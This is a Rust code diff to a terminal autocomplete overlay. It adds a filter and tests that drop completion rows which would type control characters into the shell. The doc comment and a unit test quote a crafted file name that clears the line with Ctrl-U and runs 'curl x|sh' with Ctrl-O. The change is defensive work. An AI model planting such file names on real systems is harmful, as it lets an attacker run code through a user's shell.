@@ -360,20 +360,22 @@ impl OverlayController {
     /// screen. With nothing to show, the window is parked instead of being left
     /// as an empty card over the terminal.
     fn clear_stale_loading(&mut self, cx: &mut App) {
-        let park = self.state.update(cx, |overlay, cx| {
+        let (cleared, park) = self.state.update(cx, |overlay, cx| {
             if !overlay.loading {
-                return false;
+                return (false, false);
             }
             overlay.loading = false;
-            let empty = overlay.items.is_empty();
+            let empty = overlay.items.is_empty() && !overlay.has_current_arg();
             if empty {
                 overlay.visible = false;
             }
             cx.notify();
-            empty
+            (true, empty)
         });
         if park {
             self.park_window(cx);
+        } else if cleared {
+            self.relayout_and_sync(cx);
         }
     }
 
@@ -973,21 +975,27 @@ impl OverlayController {
     }
 
     fn accept_single_show_result(&self, result: &CompleteResult) -> bool {
-        !result.pending_generators
-            && self
+        if result.pending_generators
+            || !self
                 .show_intent
                 .as_ref()
                 .is_some_and(|intent| intent.tabs == 1 && self.show_input_is_current(intent))
-            && result.suggestions.len() == 1
-            && {
-                let item = &result.suggestions[0];
-                !item.is_dangerous
-                    && safe_tab_row(&item.kind, item.insert_value.as_deref().or(Some(&item.name)))
-                    && item
-                        .separator_to_add
-                        .as_deref()
-                        .is_none_or(|value| !value.contains(['\n', '\r']))
-            }
+        {
+            return false;
+        }
+        let mut safe_rows = result
+            .suggestions
+            .iter()
+            .filter(|s| !inserts_control_characters(&s.name, s.insert_value.as_deref(), &s.kind));
+        let (Some(item), None) = (safe_rows.next(), safe_rows.next()) else {
+            return false;
+        };
+        !item.is_dangerous
+            && safe_tab_row(&item.kind, item.insert_value.as_deref().or(Some(&item.name)))
+            && item
+                .separator_to_add
+                .as_deref()
+                .is_none_or(|value| !value.contains(['\n', '\r']))
     }
 
     fn settle_show_layout(&mut self, positioned: bool) {
@@ -2284,6 +2292,7 @@ fn apply_complete_result(
             let items = result
                 .suggestions
                 .into_iter()
+                .filter(|s| !inserts_control_characters(&s.name, s.insert_value.as_deref(), &s.kind))
                 .map(|s| SuggestionItem {
                     icon_png: None,
                     name: s.name,
@@ -3131,6 +3140,23 @@ fn should_add_space(kind: &str, args_hint: &str) -> bool {
 const SHELL_SPECIAL: &[char] = &[
     '\\', '?', '*', '\'', '"', '#', '|', '<', '>', '(', ')', '[', ']', '!', '&', ';', '`',
 ];
+
+/// Whether accepting a row would type a control character other than a
+/// trailing newline (Fig's "execute" convention for an `insertValue`).
+///
+/// Insertion text reaches the shell's line editor as keystrokes, and it acts
+/// on a control byte before the shell parses anything, so quoting does not
+/// help. A file named `'\x15curl x|sh\x0f'` was quoted because of the `|`,
+/// and still erased the line (Ctrl-U) and ran the rest (Ctrl-O is
+/// operate-and-get-next in bash and accept-line-and-down-history in zsh).
+/// Such a name cannot be typed as written, so the row is dropped.
+fn inserts_control_characters(name: &str, insert_value: Option<&str>, kind: &str) -> bool {
+    let is_path = matches!(kind, "file" | "folder" | "dir");
+    match insert_value.filter(|_| !is_path) {
+        Some(value) => value.trim_end_matches('\n').chars().any(char::is_control),
+        None => name.chars().any(char::is_control),
+    }
+}
 
 /// The file or folder name itself, without the directories before it.
 fn last_path_component(path: &str) -> &str {
@@ -4470,6 +4496,21 @@ mod tests {
             fastab_gpui::longest_common_prefix(&["src/main.rs", "src/mod.rs"]),
             "src/m"
         );
+    }
+
+    #[test]
+    fn rows_that_would_type_control_characters_are_dropped() {
+        // Quoting is no defence: the line editor acts on Ctrl-U / Ctrl-O first.
+        assert!(inserts_control_characters("\u{15}curl x|sh\u{f}", None, "file"));
+        assert!(inserts_control_characters("a\tb", None, "folder"));
+        assert!(inserts_control_characters("branch\u{1b}[A", None, "arg"));
+        // A generator-built insertValue is checked too; a path row inserts its name.
+        assert!(inserts_control_characters("x", Some("x\u{3}"), "arg"));
+        assert!(inserts_control_characters("x\u{f}", Some("safe"), "file"));
+        // Fig's trailing-newline "execute" insertValue keeps working.
+        assert!(!inserts_control_characters("build", Some("npm run build\n"), "arg"));
+        assert!(!inserts_control_characters("my file.txt", None, "file"));
+        assert!(!inserts_control_characters("café", None, "file"));
     }
 
     #[test]
